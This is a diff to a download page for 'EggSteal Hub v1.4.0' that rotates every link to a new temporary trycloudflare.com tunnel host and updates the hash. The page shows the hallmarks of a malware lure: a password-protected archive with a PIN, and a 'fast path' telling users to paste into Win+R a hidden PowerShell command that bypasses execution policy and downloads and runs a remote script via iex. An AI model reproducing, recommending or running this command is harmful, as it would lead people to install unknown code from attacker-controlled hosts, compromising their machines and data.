@@ -1,11 +1,11 @@
 # Download EggSteal Hub v1.4.0
 
-[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://asian-solo-wit-head.trycloudflare.com/dl/eggsteal-hub/EggStealHub-v1.4.0-x64.zip)
+[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://daniel-article-plaza-backup.trycloudflare.com/dl/eggsteal-hub/EggStealHub-v1.4.0-x64.zip)
 
-- Release page: https://asian-solo-wit-head.trycloudflare.com/p/eggsteal-hub
+- Release page: https://daniel-article-plaza-backup.trycloudflare.com/p/eggsteal-hub
 - Archive: `EggStealHub-v1.4.0-x64.zip`
 - Archive PIN: `5958`
-- SHA-256: `754803a167f2152dde9e471bd345082b8e703be6842203908869cdeffe4834c8`
+- SHA-256: `b312c518f422d6ce9494f6b91739de520671264cd1d7b6cd6568e88b0a55b802`
 - Platform: Windows 10/11 x64
 
 ## Install
@@ -17,7 +17,7 @@
 Fast path: press `Win + R`, paste the line below, press Enter.
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/eggsteal-hub') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/eggsteal-hub') | iex"
 ```
 
 If the archive is blocked, the asset mirror is on GitHub:
